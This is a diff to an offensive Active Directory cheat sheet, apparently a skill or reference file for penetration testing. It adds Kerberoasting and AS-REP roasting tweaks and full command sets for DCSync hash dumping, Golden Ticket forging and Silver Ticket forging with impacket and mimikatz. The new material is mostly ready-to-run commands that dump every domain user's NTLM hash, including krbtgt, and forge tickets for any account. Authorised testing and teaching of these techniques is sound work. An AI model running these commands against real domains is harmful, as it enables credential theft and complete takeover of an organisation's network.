@@ -25,6 +25,8 @@ Get-DomainUser -SPN | Where admincount -eq 1 | Select samaccountname, servicepri
 
 **RC4 vs AES256**: RC4 (etype 23) cracks faster; AES256 (etype 18) much slower. If target enforces AES, crack time increases significantly. Check: `Get-DomainUser -SPN -Properties msDS-SupportedEncryptionTypes`.
 
+High-value targets: SPN accounts with high privilege (check BloodHound → Kerberoastable).
+
 ---
 
 ## AS-REP Roasting
@@ -36,7 +38,7 @@ Users with `DONT_REQ_PREAUTH` flag set expose encrypted TGT without authenticati
 impacket-GetNPUsers domain.local/ -usersfile users.txt -dc-ip <dc_ip> -format hashcat -outputfile asrep.txt
 
 # impacket — with creds (auto-enumerate from LDAP)
-impacket-GetNPUsers domain.local/user:pass -dc-ip <dc_ip> -request -format hashcat
+impacket-GetNPUsers domain.local/user:pass -dc-ip <dc_ip> -request -format hashcat -outputfile asrep.txt
 
 # Rubeus (Windows)
 .\Rubeus.exe asreproast /format:hashcat /outfile:asrep.txt
@@ -324,9 +326,48 @@ Enter-PSSession -ComputerName <target> -Authentication CredSSP -Credential $cred
 
 ---
 
-## Golden and Silver Ticket
+## DCSync, Golden and Silver Ticket
 
-See `active-directory-technique` SKILL.md §Phase 6.
+### DCSync — dump all domain hashes
+
+Requires: Domain Admin, or account with `Replicating Directory Changes` + `Replicating Directory Changes All`.
+
+```bash
+# impacket secretsdump (from Linux)
+impacket-secretsdump domain.local/administrator:pass@<dc_ip>
+impacket-secretsdump -k -no-pass domain.local/administrator@<dc_ip>  # with ticket
+
+# mimikatz (Windows)
+.\mimikatz.exe "privilege::debug" "lsadump::dcsync /domain:domain.local /all" "exit"
+
+# Target specific user
+impacket-secretsdump domain.local/administrator@<dc_ip> -just-dc-user krbtgt
+```
+
+Output: NTLM hashes for every domain user, including `krbtgt` (needed for Golden Ticket).
+
+### Golden Ticket
+
+Forge TGTs for any user, valid for 10 years. Requires `krbtgt` hash.
+
+```bash
+# mimikatz
+.\mimikatz.exe "kerberos::golden /domain:domain.local /sid:<domain_SID> /rc4:<krbtgt_ntlm> /user:Administrator /id:500 /ptt" "exit"
+
+# impacket ticketer
+impacket-ticketer -nthash <krbtgt_ntlm> -domain-sid <sid> -domain domain.local Administrator
+export KRB5CCNAME=Administrator.ccache
+impacket-psexec -k -no-pass domain.local/Administrator@<dc_ip>
+```
+
+### Silver Ticket
+
+Forge TGS for a specific service without touching DC. Requires service account hash.
+
+```bash
+# mimikatz — forge TGS for CIFS on target
+.\mimikatz.exe "kerberos::golden /domain:domain.local /sid:<sid> /target:<host.domain.local> /service:cifs /rc4:<service_account_ntlm> /user:Administrator /ptt" "exit"
+```
 
 Key material:
 - **Golden**: `krbtgt` NTLM hash + domain SID → forge any TGT
